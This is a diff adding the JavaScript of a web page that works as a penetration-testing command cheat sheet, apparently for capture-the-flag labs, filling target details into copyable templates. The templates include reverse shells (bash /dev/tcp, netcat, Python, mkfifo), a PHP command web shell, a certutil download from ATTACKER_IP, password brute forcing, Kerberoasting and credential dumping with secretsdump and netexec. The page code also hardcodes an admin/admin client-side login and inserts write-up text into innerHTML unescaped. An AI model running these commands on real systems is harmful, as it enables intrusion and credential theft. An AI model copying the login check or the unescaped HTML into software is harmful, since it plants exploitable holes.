+            { id: "wpscan", category: "web", type: "enumeration", template: "wpscan --url {{URL}} --disable-tls-checks --api-token 'YOUR_TOKEN' -e at -e ap -e u --plugins-detection aggressive" },
+            { id: "nuclei", category: "web", type: "enumeration", template: "nuclei -u {{URL}}" },
+            { id: "nikto", category: "web", type: "enumeration", template: "nikto -h {{URL}}" },
+            { id: "hydra-ftp", category: "web", type: "exploitation", template: "hydra -l {{USER}} -P /usr/share/wordlists/rockyou.txt ftp://{{IP}}" },
+            { id: "git-dumper", category: "web", type: "exploitation", template: "python3 git_dumper.py {{URL}} git_dump" },
+            { id: "wget-pspy", category: "usefull", type: "shell", template: "wget {{URL}}/pspy" },
+            { id: "wget-linpeas", category: "usefull", type: "shell", template: "wget {{URL}}/linpeas.sh" },
+            { id: "certutil-nc", category: "usefull", type: "shell", template: "certutil.exe -urlcache -f http://ATTACKER_IP/nc.exe nc.exe" },
+            { id: "find-suid", category: "usefull", type: "shell", template: "find / -perm -4000 2>/dev/null" },
+            { id: "grep-password", category: "usefull", type: "shell", template: "grep -r --color=always 'password' ." },
+            { id: "getcap", category: "usefull", type: "shell", template: "getcap -r / 2>/dev/null" },
+            { id: "python-pty", category: "usefull", type: "shell", template: "python -c 'import pty; pty.spawn(\"/bin/bash\")'" },
+            { id: "script-bash", category: "usefull", type: "shell", template: "script /dev/null -c /bin/bash" },
+            { id: "stty-raw", category: "usefull", type: "shell", template: "stty raw -echo; fg" },
+            { id: "showmount", category: "usefull", type: "shell", template: "showmount -e {{DOMAIN}}" },
+            { id: "bash-revshell", category: "revshell", type: "shell", template: "bash -i >& /dev/tcp/{{IP}}/{{PORT}} 0>&1" },
+            { id: "nc-exe-revshell", category: "revshell", type: "shell", template: "nc.exe {{IP}} {{PORT}} -e cmd" },
+            { id: "nc-bin-bash-revshell", category: "revshell", type: "shell", template: "nc -e /bin/bash {{IP}} {{PORT}}" },
+            { id: "python-revshell", category: "revshell", type: "shell", template: "python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"{{IP}}\",{{PORT}}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'" },
+            { id: "fifo-nc-revshell", category: "revshell", type: "shell", template: "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc {{IP}} {{PORT}} >/tmp/f" },
+            { id: "php-cmd-exec", category: "revshell", type: "shell", template: "<?php system($_GET[\"cmd\"]);?>" },
+            { id: "impacket-getnpusers", category: "kerberos", type: "exploitation", template: "impacket-GetNPUsers {{DOMAIN}}/ -no-pass -usersfile users.txt -dc-ip {{IP}} -format john" },
+            { id: "impacket-getuserspns", category: "kerberos", type: "exploitation", template: "impacket-GetUserSPNs -dc-host {{DC.DOMAIN}} -k -no-pass {{DOMAIN}}/{{USER}} -request" },
+            { id: "nxc-timeroast", category: "kerberos", type: "exploitation", template: "nxc smb {{DC.DOMAIN}} -u {{USER}} -M timeroast -k" },
+            { id: "john-hash", category: "kerberos", type: "exploitation", template: "john hash --wordlist=/usr/share/wordlists/rockyou.txt" },
+            { id: "targeted-kerberoast", category: "kerberos", type: "exploitation", template: "python3 targetedKerberoast.py -k --dc-host {{DC.DOMAIN}} -u {{USER}} -d {{DOMAIN}}" },
+            { id: "impacket-getst", category: "kerberos", type: "exploitation", template: "impacket-getST 'RUSTYKEY.HTB/{{USER}}' -spn 'cifs/{{DC.DOMAIN}}' -impersonate target_user -dc-ip {{IP}} -k -no-pass" },
+            { id: "username-anarchy", category: "kerberos", type: "exploitation", template: "./username-anarchy --input-file users.txt --select-format first,firstlast,first.last,firstlast[8],first[4]last[4],firstl,f.last,flast,lfirst,l.first,lastf,last,last.f,last.first,FLast,first1,fl,fmlast,firstmiddlelast,fml,FL,FirstLast,First.Last,Last > anarchy_users.txt" },
+            { id: "evil-winrm-kerberos", category: "kerberos", type: "post-exploitation", template: "evil-winrm -i {{DC.DOMAIN}} -k -u {{USER}} -r {{DOMAIN}}" },
+            { id: "netexec-ldap-gmsa", category: "kerberos", type: "post-exploitation", template: "netexec ldap {{DC.DOMAIN}} -d {{DOMAIN}} --use-kcache --gmsa," },
+            { id: "impacket-mssqlclient-kerberos", category: "kerberos", type: "post-exploitation", template: "impacket-mssqlclient -K '{{DOMAIN}}/{{USER}}@{{DC.DOMAIN}}' -no-pass" },
+            { id: "impacket-psexec-kerberos", category: "kerberos", type: "post-exploitation", template: "impacket-psexec -k -no-pass '{{DOMAIN}}/{{USER}}@{{DC.DOMAIN}}'" },
+            { id: "impacket-secretsdump-kerberos", category: "kerberos", type: "post-exploitation", template: "impacket-secretsdump -k -no-pass {{DOMAIN}}/{{USER}}@{{DC.DOMAIN}}" },
+            { id: "impacket-wmiexec-kerberos", category: "kerberos", type: "post-exploitation", template: "impacket-wmiexec -k -no-pass {{DOMAIN}}/{{USER}}@{{DC.DOMAIN}}" },
+            { id: "netexec-smb-sam-kerberos", category: "kerberos", type: "post-exploitation", template: "netexec smb {{DC.DOMAIN}} -d {{DOMAIN}} --use-kcache --sam" },
+            { id: "netexec-smb-lsa-kerberos", category: "kerberos", type: "post-exploitation", template: "netexec smb {{DC.DOMAIN}} -d {{DOMAIN}} --use-kcache --lsa" },
+            { id: "certipy-ad-auth-kerberos", category: "kerberos", type: "post-exploitation", template: "certipy-ad auth -pfx administrator.pfx -ldap-shell -dc-ip {{IP}}" },
+            { id: "netexec-smb-generate-krb5", category: "kerberos", type: "enumeration", template: "netexec smb {{DOMAIN}} -k -u {{USER}} --generate-krb5-file filename.conf" },
+            { id: "export-krb5ccname", category: "kerberos", type: "enumeration", template: "export KRB5CCNAME=\"$PWD/{{USER}}.ccache\"" },
+            { id: "bloodhound-python-kerberos", category: "kerberos", type: "enumeration", template: "bloodhound-python -d {{DOMAIN}} -u {{USER}} -ns {{IP}} -c all -k -no-pass" },
+            { id: "netexec-smb-kcache-users", category: "kerberos", type: "enumeration", template: "netexec smb {{DC.DOMAIN}} -d {{DOMAIN}} --use-kcache --users" },
+            { id: "netexec-smb-kcache-shares", category: "kerberos", type: "enumeration", template: "netexec smb {{DC.DOMAIN}} -d {{DOMAIN}} --use-kcache --shares" },
+            { id: "netexec-smb-kcache-pass-pol", category: "kerberos", type: "enumeration", template: "netexec smb {{DC.DOMAIN}} -d {{DOMAIN}} --use-kcache --pass-pol" },
+            { id: "netexec-smb-kcache-rid-brute", category: "kerberos", type: "enumeration", template: "netexec smb {{DC.DOMAIN}} -d {{DOMAIN}} --use-kcache --rid-brute" },
+            { id: "netexec-ldap-kcache-users", category: "kerberos", type: "enumeration", template: "netexec ldap {{DC.DOMAIN}} -d {{DOMAIN}} --use-kcache --users" },
+            { id: "impacket-smbclient-k", category: "kerberos", type: "enumeration", template: "impacket-smbclient -k '{{DOMAIN}}/{{USER}}@{{DC.DOMAIN}}' -no-pass" },
+            { id: "impacket-lookupsid-k", category: "kerberos", type: "enumeration", template: "impacket-lookupsid -k -no-pass {{DOMAIN}}/{{USER}}@{{DC.DOMAIN}}" },
+            { id: "certipy-ad-find-k", category: "kerberos", type: "enumeration", template: "certipy-ad find -k -no-pass -u {{USER}}@{{DOMAIN}} -target {{DC.DOMAIN}} -dc-host {{DC.DOMAIN}} -dc-ip {{IP}} -vulnerable" },
+            { id: "enum4linux", category: "active-directory", type: "enumeration", template: "enum4linux {{IP}}" },
+            { id: "enum4linux-ng", category: "active-directory", type: "enumeration", template: "enum4linux-ng {{IP}}" },
+            { id: "ssh-user-ip", category: "active-directory", type: "enumeration", template: "ssh {{USER}}@{{IP}}" },
+            { id: "ssh-id-rsa", category: "active-directory", type: "enumeration", template: "ssh {{USER}}@{{IP}} -i id_rsa" },
+            { id: "ftp-a", category: "active-directory", type: "enumeration", template: "ftp -a {{IP}}" },
+            { id: "ftp-user-ip", category: "active-directory", type: "enumeration", template: "ftp {{USER}}@{{IP}}" },
+            { id: "impacket-getnpusers-ad", category: "active-directory", type: "exploitation", template: "impacket-GetNPUsers {{DOMAIN}}/ -no-pass -usersfile users.txt -dc-ip {{IP}} -format john" },
+            { id: "impacket-getuserspns-ad", category: "active-directory", type: "exploitation", template: "impacket-GetUserSPNs -dc-ip {{IP}} {{DOMAIN}}/{{USER}}:'{{PASSWORD}}' -request" },
+            { id: "impacket-gettgt-ad", category: "active-directory", type: "exploitation", template: "impacket-getTGT {{DOMAIN}}/'{{USER}}':'{{PASSWORD}}' -dc-ip {{IP}}" },
+            { id: "john-hash-ad", category: "active-directory", type: "exploitation", template: "john hash.txt --wordlist=/usr/share/wordlists/rockyou.txt" },
+            { id: "netexec-smb-password-file", category: "active-directory", type: "exploitation", template: "netexec smb {{IP}} -u {{USER}} -p password.txt --continue-on-succes" },
+            { id: "netexec-smb-users-file", category: "active-directory", type: "exploitation", template: "netexec smb {{IP}} -u users.txt -p '{{PASSWORD}}' --continue-on-succes" },
+            { id: "targeted-kerberoast-ad", category: "active-directory", type: "exploitation", template: "python3 targetedKerberoast.py -v -d {{DOMAIN}} -u {{USER}} -p '{{PASSWORD}}' --request-user TARGET_USER" },
+            { id: "rlwrap-nc", category: "active-directory", type: "exploitation", template: "rlwrap -cAr nc -nlvp {{PORT}}" },
+            { id: "impacket-getst-ad", category: "active-directory", type: "exploitation", template: "impacket-getST -spn 'cifs/{{DC.DOMAIN}}' -impersonate 'target_user' '{{DOMAIN}}/{{USER}}:{{PASSWORD}}'" },
+            { id: "username-anarchy-ad", category: "active-directory", type: "exploitation", template: "./username-anarchy --input-file users.txt --select-format first,firstlast,first.last,firstlast[8],first[4]last[4],firstl,f.last,flast,lfirst,l.first,lastf,last,last.f,last.first,FLast,first1,fl,fmlast,firstmiddlelast,fml,FL,FirstLast,First.Last,Last > anarchy_users.txt" },
+            { id: "evil-winrm", category: "active-directory", type: "post-exploitation", template: "evil-winrm -i {{DOMAIN}} -u {{USER}} -p '{{PASSWORD}}'" },
+            { id: "xfreerdp", category: "active-directory", type: "post-exploitation", template: "xfreerdp3 /u:{{USER}} /p:'{{PASSWORD}}' /v:{{IP}}" },
+            { id: "impacket-mssqlclient", category: "active-directory", type: "post-exploitation", template: "impacket-mssqlclient {{USER}}@{{IP}} -windows-auth" },
+            { id: "impacket-psexec", category: "active-directory", type: "post-exploitation", template: "impacket-psexec {{DOMAIN}}/{{USER}}:'{{PASSWORD}}'@{{IP}}" },
+            { id: "impacket-secretsdump", category: "active-directory", type: "post-exploitation", template: "impacket-secretsdump {{DOMAIN}}/{{USER}}:'{{PASSWORD}}'@{{IP}}" },
+            { id: "impacket-secretsdump-local", category: "active-directory", type: "post-exploitation", template: "impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL" },
+            { id: "impacket-wmiexec", category: "active-directory", type: "post-exploitation", template: "impacket-wmiexec {{DOMAIN}}/{{USER}}:'{{PASSWORD}}'@{{IP}}" },
+            { id: "netexec-ldap-gmsa", category: "active-directory", type: "post-exploitation", template: "netexec ldap {IP} -u {{USER}} -p '{{PASSWORD}} -d {{DOMAIN}} --gmsa," },
+            { id: "gmsa-dumper", category: "active-directory", type: "post-exploitation", template: "python3 gMSADumper.py -u {{USER}} -p '{{PASSWORD}}' -d {{DOMAIN}}" },
+            { id: "netexec-smb-sam", category: "active-directory", type: "post-exploitation", template: "netexec smb {{IP}} --local-auth -u {{USER}} -p '{{PASSWORD}}' --sam" },
+            { id: "netexec-smb-lsa", category: "active-directory", type: "post-exploitation", template: "netexec smb {{IP}} --local-auth -u {{USER}} -p '{{PASSWORD}}' --lsa" },
+            { id: "impacket-reg", category: "active-directory", type: "post-exploitation", template: "impacket-reg {{DOMAIN}}/{{USER}}:{{PASSWORD}}@{{IP}} query -keyName HKLM\\SOFTWARE\\" },
+            { id: "certipy-ad-auth", category: "active-directory", type: "post-exploitation", template: "certipy-ad auth -pfx administrator.pfx -ldap-shell -dc-ip {{IP}}" },
+        ];
+
+        // Global state variables
+        let url = "";
+        let ip = "";
+        let port = "";
+        let user = "";
+        let password = "";
+        let domain = "";
+        let dcDomain = "";
+        let searchTerm = "";
+        let activeTab = "active-directory"; // Default active tab
+        let selectedTypes = {
+            enumeration: true,
+            exploitation: true,
+            "post-exploitation": true,
+            shell: true,
+        };
+        let isLoggedIn = false; // Admin login state
+        let writeups = JSON.parse(localStorage.getItem('writeups') || '[]'); // Load writeups from local storage
+
+        // Theme definitions
+        const themes = {
+            "Default": {
+                "--theme-bg": "black",
+                "--theme-text": "white",
+                "--theme-card": "black",
+                "--theme-card-text": "white",
+                "--theme-border": "rgba(255, 255, 255, 0.2)",
+                "--glitch-color1": "#00ff00",
+                "--glitch-color2": "#ff00ff",
+                "--glitch-color3": "#00ffff",
+            },
+            "Light": {
+                "--theme-bg": "#f0f0f0",
+                "--theme-text": "#333",
+                "--theme-card": "white",
+                "--theme-card-text": "#333",
+                "--theme-border": "#ccc",
+                "--glitch-color1": "#007bff",
+                "--glitch-color2": "#ff007b",
+                "--glitch-color3": "#00ffff",
+            },
+            "Glitch": {
+                "--theme-bg": "#1a001a",
+                "--theme-text": "#00ff00",
+                "--theme-card": "#0d000d",
+                "--theme-card-text": "#00ff00",
+                "--theme-border": "#ff00ff",
+                "--glitch-color1": "#00ff00",
+                "--glitch-color2": "#ff00ff",
+                "--glitch-color3": "#00ffff",
+            },
+        };
+
+        // DOM Elements
+        const root = document.documentElement;
+        const pageTitle = document.getElementById("page-title");
+        const mainHeaderTitle = document.getElementById("main-header-title");
+        const urlInput = document.getElementById("url-input");
+        const ipInput = document.getElementById("ip-input");
+        const portInput = document.getElementById("port-input");
+        const userInput = document.getElementById("user-input");
+        const passwordInput = document.getElementById("password-input");
+        const domainInput = document.getElementById("domain-input");
+        const dcDomainInput = document.getElementById("dc-domain-input");
+        const searchInput = document.getElementById("search-input");
+        const commandTabs = document.getElementById("command-tabs");
+        const commandOutput = document.getElementById("command-output");
+        const toastContainer = document.getElementById("toast-container");
+        const themeSelector = document.getElementById("theme-selector");
+        const navLinks = document.querySelectorAll('nav a');
+        const pageSections = document.querySelectorAll('.page-section');
+
+        // Login/Admin elements
+        const loginForm = document.getElementById('login-form');
+        const loginFormElements = document.getElementById('login-form-elements');
+        const loginUsernameInput = document.getElementById('login-username');
+        const loginPasswordInput = document.getElementById('login-password');
+        const loginMessage = document.getElementById('login-message');
+        const adminPanel = document.getElementById('admin-panel');
+        const adminPanelTitle = document.getElementById('admin-panel-title');
+        const addWriteupForm = document.getElementById('add-writeup-form');
+        const writeupTitleInput = document.getElementById('writeup-title');
+        const writeupContentInput = document.getElementById('writeup-content');
+        const adminWriteupsList = document.getElementById('admin-writeups-list');
+        const writeupsContent = document.getElementById('writeups-content');
+
+
+        // Helper to replace placeholders
+        function replacePlaceholders(template) {
+            return template
+                .replace(/{{URL}}/g, url)
+                .replace(/{{IP}}/g, ip)
+                .replace(/{{PORT}}/g, port)
+                .replace(/{{USER}}/g, user)
+                .replace(/{{PASSWORD}}/g, password)
+                .replace(/{{DOMAIN}}/g, domain)
+                .replace(/{{DC.DOMAIN}}/g, dcDomain);
+        }
+
+        // Function to render commands
+        function renderCommands() {
+            const filteredCommands = allCommands
+                .filter((cmd) => cmd.category === activeTab)
+                .filter((cmd) => selectedTypes[cmd.type])
+                .filter(
+                    (cmd) =>
+                        cmd.template.toLowerCase().includes(searchTerm.toLowerCase()) ||
+                        cmd.id.toLowerCase().includes(searchTerm.toLowerCase())
+                );
+
+            commandOutput.innerHTML = ""; // Clear previous commands
+
+            if (filteredCommands.length === 0) {
+                commandOutput.innerHTML = '<div class="no-commands">No commands found for the selected criteria.</div>';
+                return;
+            }
+
+            filteredCommands.forEach((cmd) => {
+                const commandItem = document.createElement("div");
+                commandItem.className = "command-item";
+
+                const commandText = document.createElement("span");
+                commandText.className = "command-text";
+                commandText.textContent = replacePlaceholders(cmd.template);
+
+                const copyButton = document.createElement("button");
+                copyButton.className = "copy-button";
+                copyButton.textContent = "COPY";
+                copyButton.onclick = () => handleCopy(replacePlaceholders(cmd.template));
+
+                commandItem.appendChild(commandText);
+                commandItem.appendChild(copyButton);
+                commandOutput.appendChild(commandItem);
+            });
+        }
+
+        // Handle copy to clipboard
+        function handleCopy(text) {
+            // Try using the modern Clipboard API first
+            if (navigator.clipboard && navigator.clipboard.writeText) {
+                navigator.clipboard.writeText(text)
+                    .then(() => showToast("Command copied to clipboard!"))
+                    .catch((err) => {
+                        console.error("Clipboard API failed: ", err);
+                        // Fall back to the older execCommand method
+                        fallbackCopy(text);
+                    });
+            } else {
+                // Browser doesn't support Clipboard API, use fallback
+                fallbackCopy(text);
+            }
+        }
+        
+        // Fallback copy method using execCommand
+        function fallbackCopy(text) {
+            const textArea = document.createElement("textarea");
+            textArea.value = text;
+            
+            // Make the textarea out of viewport
+            textArea.style.position = "fixed";
+            textArea.style.left = "-999999px";
+            textArea.style.top = "-999999px";
+            document.body.appendChild(textArea);
+            
+            // Save current selection
+            const selected = document.getSelection().rangeCount > 0 ? 
+                document.getSelection().getRangeAt(0) : false;
+            
+            // Select the text
+            textArea.select();
+            textArea.setSelectionRange(0, 99999); // For mobile devices
+            
+            // Copy the text
+            let success = false;
+            try {
+                success = document.execCommand("copy");
+                if (success) {
+                    showToast("Command copied to clipboard!");
+                } else {
+                    showToast("Copy failed. Please copy manually.");
+                }
+            } catch (err) {
+                console.error("execCommand failed: ", err);
+                showToast("Copy failed. Please copy manually.");
+            }
+            
+            // Remove the textarea
+            document.body.removeChild(textArea);
+            
+            // Restore original selection if it existed
+            if (selected) {
+                document.getSelection().removeAllRanges();
+                document.getSelection().addRange(selected);
+            }
+        }
+
+        // Basic Toast Notification
+        function showToast(message) {
+            const toastDiv = document.createElement("div");
+            toastDiv.className = "toast";
+            toastDiv.textContent = message;
+            toastContainer.appendChild(toastDiv);
+
+            // Show the toast
+            setTimeout(() => {
+                toastDiv.classList.add("show");
+            }, 10); // Small delay for transition
+
+            // Hide and remove the toast after some time
+            setTimeout(() => {
+                toastDiv.classList.remove("show");
+                toastDiv.addEventListener('transitionend', () => toastDiv.remove());
+            }, 3000);
+        }
+
+        // Theme management functions
+        function populateThemeSelector() {
+            for (const themeName in themes) {
+                const option = document.createElement('option');
+                option.value = themeName;
+                option.textContent = themeName;
+                themeSelector.appendChild(option);
+            }
+            // Load saved theme or set default
+            const savedTheme = localStorage.getItem('selectedTheme') || 'Default';
+            themeSelector.value = savedTheme;
+            applyTheme(savedTheme);
+        }
+
+        function applyTheme(themeName) {
+            const theme = themes[themeName];
+            for (const cssVar in theme) {
+                root.style.setProperty(cssVar, theme[cssVar]);
+            }
+            localStorage.setItem('selectedTheme', themeName);
+
+            // Apply glitch class if theme is Glitch
+            if (themeName === 'Glitch') {
+                mainHeaderTitle.classList.add('glitch-text');
+                loginForm.querySelector('h2').classList.add('glitch-text');
+            } else {
+                mainHeaderTitle.classList.remove('glitch-text');
+                loginForm.querySelector('h2').classList.remove('glitch-text');
+            }
+        }
+
+        // Page navigation functions
+        function showPage(pageId) {
+            pageSections.forEach(section => {
+                section.classList.remove('active');
+            });
+            document.getElementById(pageId).classList.add('active');
+
+            // Update header title
+            if (pageId === 'login-admin' && isLoggedIn) {
+                mainHeaderTitle.textContent = 'SCRIPTS ADMIN';
+                pageTitle.textContent = 'SCRIPTS ADMIN';
+            } else {
+                mainHeaderTitle.textContent = 'scripts';
+                pageTitle.textContent = 'scripts';
+            }
+
+            // Re-render commands if returning to commands page
+            if (pageId === 'commands-page') {
+                renderCommands();
+            }
+            // Re-render writeups if going to writeups page
+            if (pageId === 'writeups-page') {
+                renderWriteups();
+            }
+        }
+
+        // Admin Panel Functions
+        function renderWriteups() {
+            writeupsContent.innerHTML = ''; // Clear public writeups list
+            adminWriteupsList.innerHTML = '<h3>Existing Writeups</h3>'; // Clear admin list
+
+            if (writeups.length === 0) {
+                writeupsContent.innerHTML = '<div class="no-commands">No writeups available yet.</div>';
+                adminWriteupsList.innerHTML += '<div class="no-commands">No writeups added yet.</div>';
+                return;
+            }
+
+            writeups.forEach((writeup, index) => {
+                // For public view
+                const publicWriteupItem = document.createElement('div');
+                publicWriteupItem.className = 'writeup-item';
+                publicWriteupItem.innerHTML = `<h3>${writeup.title}</h3><p>${writeup.content}</p>`;
+                writeupsContent.appendChild(publicWriteupItem);
+
+                // For admin view
+                const adminWriteupItem = document.createElement('div');
+                adminWriteupItem.className = 'writeup-item';
+                adminWriteupItem.innerHTML = `
+                    <h3>${writeup.title}</h3>
+                    <p>${writeup.content}</p>
+                    <button class="copy-button" data-index="${index}" data-action="delete-writeup">Delete</button>
+                `;
+                adminWriteupsList.appendChild(adminWriteupItem);
+            });
+        }
+
+        // Event Listeners for Inputs
+        urlInput.addEventListener("input", (e) => { url = e.target.value; renderCommands(); });
+        ipInput.addEventListener("input", (e) => { ip = e.target.value; renderCommands(); });
+        portInput.addEventListener("input", (e) => { port = e.target.value; renderCommands(); });
+        userInput.addEventListener("input", (e) => { user = e.target.value; renderCommands(); });
+        passwordInput.addEventListener("input", (e) => { password = e.target.value; renderCommands(); });
+        domainInput.addEventListener("input", (e) => { domain = e.target.value; renderCommands(); });
+        dcDomainInput.addEventListener("input", (e) => { dcDomain = e.target.value; renderCommands(); });
+        searchInput.addEventListener("input", (e) => { searchTerm = e.target.value; renderCommands(); });
+
+        // Event Listeners for Tabs
+        commandTabs.addEventListener("click", (e) => {
+            const target = e.target;
+            if (target.classList.contains("tabs-trigger")) {
+                document.querySelectorAll(".tabs-trigger").forEach((tab) => {
+                    tab.classList.remove("active");
+                });
+                target.classList.add("active");
+                activeTab = target.dataset.category;
+                renderCommands();
+            }
+        });
+
+        // Event Listeners for Checkboxes
+        document.querySelectorAll('.checkbox-item input[type="checkbox"]').forEach((checkbox) => {
+            checkbox.addEventListener("change", (e) => {
+                const type = e.target.dataset.type;
+                selectedTypes[type] = e.target.checked;
+                renderCommands();
+            });
+        });
+
+        // Theme selector change
+        themeSelector.addEventListener('change', (e) => {
+            applyTheme(e.target.value);
+        });
+
+        // Navigation links
+        navLinks.forEach(link => {
+            link.addEventListener('click', (e) => {
+                e.preventDefault();
+                const pageId = e.target.dataset.page + '-page';
+                showPage(pageId);
+            });
+        });
+
+        // Login form submission
+        loginFormElements.addEventListener('submit', (e) => {
+            e.preventDefault();
+            const username = loginUsernameInput.value;
+            const pass = loginPasswordInput.value;
+
+            if (username === 'admin' && pass === 'admin') {
+                isLoggedIn = true;
+                loginForm.style.display = 'none';
+                adminPanel.style.display = 'block';
+                mainHeaderTitle.textContent = 'SCRIPTS ADMIN';
+                pageTitle.textContent = 'SCRIPTS ADMIN';
+                renderWriteups(); // Render writeups in admin panel
+                showToast('Logged in as admin!');
+            } else {
+                loginMessage.textContent = 'Invalid username or password.';
+                showToast('Login failed!');
+            }
+        });
+
+        // Add writeup form submission
+        addWriteupForm.addEventListener('submit', (e) => {
+            e.preventDefault();
+            const title = writeupTitleInput.value;
+            const content = writeupContentInput.value;
+
+            if (title && content) {
+                writeups.push({ title, content });
+                localStorage.setItem('writeups', JSON.stringify(writeups));
+                writeupTitleInput.value = '';
+                writeupContentInput.value = '';
+                renderWriteups();
+                showToast('Writeup added successfully!');
+            } else {
+                showToast('Please fill in both title and content.');
+            }
+        });
+
+        // Delete writeup from admin panel
+        adminWriteupsList.addEventListener('click', (e) => {
+            const target = e.target;
+            if (target.dataset.action === 'delete-writeup') {
+                const index = parseInt(target.dataset.index);
+                if (!isNaN(index) && index >= 0 && index < writeups.length) {
+                    writeups.splice(index, 1);
+                    localStorage.setItem('writeups', JSON.stringify(writeups));
+                    renderWriteups();
+                    showToast('Writeup deleted!');
+                }
+            }
+        });
+
+        // Initial setup
+        populateThemeSelector();
+        showPage('commands-page'); // Start on the commands page
+        renderWriteups(); // Initial render for writeups page
+    </script>
+</body>
+</html>
